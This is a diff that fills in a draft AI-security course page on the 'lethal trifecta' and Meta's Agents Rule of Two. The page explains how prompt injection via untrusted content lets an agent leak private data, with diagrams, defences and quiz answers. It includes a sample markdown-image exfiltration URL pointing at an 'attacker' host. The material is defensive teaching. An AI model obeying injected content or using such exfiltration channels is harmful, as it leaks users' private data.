@@ -1,70 +1,108 @@
-<!-- asp:meta id=T04 level=101 status=planned last_reviewed=never template=concept -->
+<!-- asp:meta id=T04 level=101 status=draft last_reviewed=2026-11 template=concept -->
 # The lethal trifecta & the agents rule of two
 
-> **ASP-T04** · 🟢 101 · Status: 🚧 Planned · Last reviewed: —
-
-<!-- asp:planned-outline:start (delete this block once the page is written) -->
-> [!NOTE]
-> **Planned outline.** This page is a stub. Want to write it? See [CONTRIBUTING.md](../CONTRIBUTING.md).
->
-> - **Covers:** private data + untrusted content + external communication; choose at most two per session
-> - **Diagrams:** trifecta Venn (hero); rule-of-two diagram
-> - **Related:** D04, L04
-<!-- asp:planned-outline:end -->
+> **ASP-T04** · 🟢 101 · Status: ✍️ Draft · Last reviewed: 2026-11
 
 ## TL;DR
 
-<!-- Three lines max. What is it, why does it matter, what's the one thing to remember? -->
+Coined by Simon Willison in June 2025, the **Lethal Trifecta** occurs whenever an AI agent session simultaneously has **(1) access to private data**, **(2) exposure to untrusted content**, and **(3) the ability to communicate externally**. Meta AI formalized the defensive counterpart as the **Agents Rule of Two** in October 2025: inside any session, satisfy **at most two** of those three properties unless a human approves or an architectural isolation boundary sits in between.
 
 ## 🧠 Everyday analogy
 
-<!-- One short analogy a non-engineer would understand. -->
+A fire needs **fuel**, **oxygen**, and **heat**. You do not keep a campfire from spreading by lecturing each spark; you remove one of the three ingredients. Removing any single leg of the lethal trifecta turns an unpreventable prompt injection into a harmless failure.
 
 ## The picture
 
-<!-- At least one original diagram. Use the shared classDefs from diagrams/classdefs.md. -->
+### 1 · The Lethal Trifecta
+
+```mermaid
+flowchart TB
+    classDef leg fill:#ffebe9,stroke:#cf222e,color:#82071e
+    classDef bad fill:#24292f,stroke:#000000,color:#ffffff
+
+    P["🟪 Leg 1: Private data<br/>(files, DBs, secrets, private repos)"]:::leg
+    U["🟥 Leg 2: Untrusted content<br/>(web, inbound email, public issues)"]:::leg
+    E["🟦 Leg 3: External communication<br/>(HTTP, email, PRs, markdown images)"]:::leg
+    X["💥 Silent data exfiltration<br/>(1 injection = breach)"]:::bad
+
+    P --> X
+    U --> X
+    E --> X
+    linkStyle 0,1,2 stroke:#cf222e,stroke-width:3px
+```
+
+When all three legs coexist in one LLM context window, an attacker only needs to slip instructions into Leg 2 to steal Leg 1 over Leg 3 — even with zero bugs in any tool.
+
+### 2 · Applying the Rule of Two (pick at most two)
 
 ```mermaid
 flowchart LR
-    A["Concept"] --> B["Diagram goes here"]
+    classDef safe fill:#dafbe1,stroke:#1a7f37,color:#116329
+    classDef blocked fill:#fff8c5,stroke:#9a6700,color:#4d2d00
+
+    A["Option A: Drop Private Data<br/>(Public PR summarizer)"]:::safe --> R1["Untrusted + External OK<br/>(Nothing confidential to steal)"]:::blocked
+    B["Option B: Drop Untrusted Input<br/>(Internal weekly-report mailer)"]:::safe --> R2["Private + External OK<br/>(No outsider can inject orders)"]:::blocked
+    C["Option C: Drop External Egress<br/>(Local code/inbox reader)"]:::safe --> R3["Private + Untrusted OK<br/>(Secrets stay trapped locally)"]:::blocked
 ```
+
+Every safe single-session design drops at least one of the three legs; if a workflow genuinely needs all three, it must split the work across isolated sessions or require explicit, content-bound human approval.
 
 ## How it works
 
-<!-- The explanation. Short paragraphs, concrete examples, defanged code where useful. -->
+### Each leg in concrete engineering terms
 
-## 🔁 Classic analog · 🤖 Why it matters for AI
+1. **Private data (`Confidentiality = PRIVATE/SECRET`):** Local files, `.env` keys, private GitHub repositories, CRM records, internal Slack/Confluence, user cookies.
+2. **Untrusted content (`Integrity = UNTRUSTED`):** Inbound emails, third-party GitHub issues/PRs, support tickets, scraped web pages, search results, third-party MCP `tools/list` metadata.
+3. **External communication (`Egress`):** Sending emails, opening public PRs/comments, calling `fetch(url)` with query strings, DNS lookups, **or rendering Markdown images/links in the user's UI** (`A05`, `B01`, [Lab L03](../labs/L03-markdown-image-exfil/README.md)).
 
-<!-- Fundamentals pages: "Why it matters for AI" with forward links.
-     AI pages: "Classic analog" with backward links to Part 1. -->
+### Subtle traps that smuggle the 3rd leg back in
+
+- **"We have no HTTP send tool!"** → If the chat UI auto-fetches Markdown images `![](https://attacker/?d=...)` or prefetches links, Leg 3 is still present ([B01](../06-breach-anatomies/B01-echoleak.md), [B11](../06-breach-anatomies/B11-forcedleak.md)).
+- **"Our SQL tool is read-only, and we only read support tickets!"** → Writing back a reply to the customer's support ticket *is* Leg 3 ([B04](../06-breach-anatomies/B04-supabase-mcp.md)).
+- **"The model only summarizes public web pages, then later the developer checks `.env`."** → Inside one long-lived session, Leg 2 + Leg 1 accumulate over time across turns ([Lab L04](../labs/L04-lethal-trifecta/README.md)).
+
+### What if you truly need all three?
+
+Under Meta's **Agents Rule of Two**, when a single user workflow needs all three properties, you must separate or gate them structurally:
+- **Session splitting / Dual LLM (`D02`, `K06`):** Run untrusted reading inside an isolated session that holds no private credentials and no egress tools.
+- **Dynamic session tainting (`K13`):** Allow private reads OR untrusted reads in isolation, and lock external egress the moment a single session combines both (this is the fix you implement in [Lab L04](../labs/L04-lethal-trifecta/README.md)!).
+- **Content-bound human approval (`D06`):** Pause before Leg 3 executes and show the user the exact destination and payload, avoiding approval fatigue.
+
+## 🔁 Classic analog · Information Flow Control (Bell-LaPadula & Biba)
+
+The lethal trifecta is a crisp restatement of classic **lattice information-flow control (`F17`)**: combining **low integrity** inputs (untrusted) with **high confidentiality** data (private) creates an illegal **write-down** path unless outbound flows are blocked (`no write down`) or mediated by a trusted declassifier.
 
 ## Common misconceptions
 
-- <!-- misconception → correction -->
+- **Misconception:** "Our MCP servers are separate tools, so the lethal trifecta doesn't apply." **Correction:** Every MCP server shares the **same LLM context window** (`P07`). If Server A reads private data, Server B reads untrusted issues, and Server C can post publicly, the host session has all three legs (`B02`).
+- **Misconception:** "We removed `curl` and `send_email`, so there is no external communication." **Correction:** Check Markdown image/link rendering, DNS lookups, webhook connectors, and shared CRM/issue comments (`A05`).
 
 ## ✅ Check yourself
 
-<details><summary>Question 1</summary>
+<details><summary>Question 1: Name the three legs of Simon Willison's Lethal Trifecta.</summary>
 
-Answer.
-
-</details>
-
-<details><summary>Question 2</summary>
-
-Answer.
+1) Access to private data, 2) Exposure to untrusted content, and 3) The ability to communicate externally (an exfiltration channel).
 
 </details>
 
-<details><summary>Question 3</summary>
+<details><summary>Question 2: What does Meta AI's Agents Rule of Two state?</summary>
 
-Answer.
+An agent should satisfy no more than two of the three lethal-trifecta properties within a single session without human-in-the-loop approval or architectural isolation between them.
+
+</details>
+
+<details><summary>Question 3: In Lab L04, why can Priya still summarize her inbox AND still send her weekly report after applying the Rule of Two?</summary>
+
+Summarizing the inbox uses only `untrusted` data (no external send); sending the weekly report uses only `private` data + `sink` (no untrusted input). Neither workflow triggers the three-leg combination in one session.
 
 </details>
 
 ## Further reading
 
-<!-- Primary sources first. Every link must be opened and checked by a human. -->
+- [Lab L04 · The lethal trifecta email agent](../labs/L04-lethal-trifecta/README.md) (practice breaking and fixing all three legs)
+- [Simon Willison (Jun 16, 2025), *The lethal trifecta for AI agents*](https://simonwillison.net/2025/Jun/16/the-lethal-trifecta/)
+- [Meta AI (Oct 31, 2025), *Agents Rule of Two: A Practical Approach to AI Agent Security*](https://ai.meta.com/blog/practical-ai-agent-security/)
+- [F17 · Information-flow control, made intuitive](../01-security-fundamentals/F17-information-flow-control.md)
 
 ---
 [⬅ Back to Part 3](README.md) · [🏠 Home](../README.md)
